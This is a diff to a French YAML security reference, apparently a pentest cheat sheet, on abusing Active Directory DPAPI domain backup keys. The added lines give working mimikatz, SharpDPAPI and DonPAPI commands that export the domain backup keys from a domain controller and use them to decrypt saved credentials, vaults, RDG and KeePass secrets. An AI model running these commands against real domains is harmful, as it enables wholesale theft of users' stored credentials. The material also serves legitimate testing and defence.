@@ -34,5 +34,7 @@ sections:
       - "**Parade** : limiter les sessions DA (workstation attack inverse), Credential Guard, LAPS pour les comptes locaux."
   - titre: Outils
     points:
-      - "mimikatz `lsadump::backupkeys /server:DC01 /system`."
-      - "`DonPAPI` ou `SharpDPAPI triage` après récupération de la clé."
+
+      - "Sur un DC en SYSTEM : mimikatz `lsadump::backupkeys /export` — les `.pvk` (clés de sauvegarde DPAPI du domaine) tombent ; à distance avec un admin du domaine : `SharpDPAPI.exe backupkey /server:dc01.domaine.lab /nowrap`."
+      - "Déchiffrer : `SharpDPAPI.exe machinetriage /pvk:key.pvk` sur un poste, ou `SharpDPAPI.exe triage /rpc` pour aller chercher les maîtres sur le DC sans la clé ; depuis Linux, `donpapi collect -u administrateur -p motdepasse -d domaine.lab -t ALL --fetch-pvk` collecte secrets et maîtres DPAPI."
+      - "Plus fin : `SharpDPAPI.exe masterkeys /pvk:key.pvk`, puis `credentials /pvk:key.pvk`, `vaults /pvk:key.pvk`, `rdg /unprotect`, `keepass`."
